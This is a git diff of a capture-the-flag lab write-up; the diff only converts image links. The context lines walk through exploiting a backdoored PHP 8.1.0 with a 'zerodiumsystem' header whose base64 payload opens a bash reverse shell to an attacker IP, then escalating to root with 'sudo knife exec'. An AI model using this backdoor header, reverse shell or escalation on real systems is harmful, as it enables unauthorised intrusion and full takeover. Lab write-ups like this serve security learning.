@@ -4,20 +4,20 @@ IP: 10.129.149.45
 
 nmap: 
 
-![[Pasted image 20261213173946.png]]
+![](<images/Pasted image 20261213173946.png>)
 
 
 
 website: 
 
-![[Pasted image 20261213180104.png]]
+![](<images/Pasted image 20261213180104.png>)
 
 
 the website is a fairly simple one, there are only two endpoints that I was able to retrieve by fuzzing /server-status and /index.php
 
 index.php already tells us that this website is running php in the backend, we can further check what version it is using wappalyzer but that didnt tell me 8.1.0 is a farely old php version but just research that specific version alone is going to steer you the wrong way.
 
-![[Pasted image 20261213180404.png]]
+![](<images/Pasted image 20261213180404.png>)
 
 
 after examining the web request we can see find the vulnerability of this website 
@@ -69,7 +69,7 @@ User-Agentt: zerodiumsystem('echo "YmFzaCAtaSAgPiYgL2Rldi90Y3AvMTAuMTAuMTcuMTM3L
 
  and we land a shell as the user james and grab the user flag
 
-![[Pasted image 20261213182019.png]]
+![](<images/Pasted image 20261213182019.png>)
 
 
 
@@ -84,13 +84,13 @@ to start off priv esc we check sudo
 sudo -l
 ```
 
-![[Pasted image 20261213182700.png]]
+![](<images/Pasted image 20261213182700.png>)
 
 we see that the user james can run knife as root and its located in /usr/bin
 
 we can use GTFObins to see exactly how can exploit this vulnerability and privesc to root
 
-![[Pasted image 20261213183527.png]]
+![](<images/Pasted image 20261213183527.png>)
 
 
 in it we can see that we can run a knife exec -E '...' and that lets us run any ruby command we want, we can test this and get a ruby reverse shell from revshell.com
@@ -112,5 +112,5 @@ but after doing some digging and understanding ruby code a bit better we can sim
 sudo knife exec -E 'exec "/bin/sh"'
 ```
 
-![[Pasted image 20261213185420.png]]
+![](<images/Pasted image 20261213185420.png>)
 
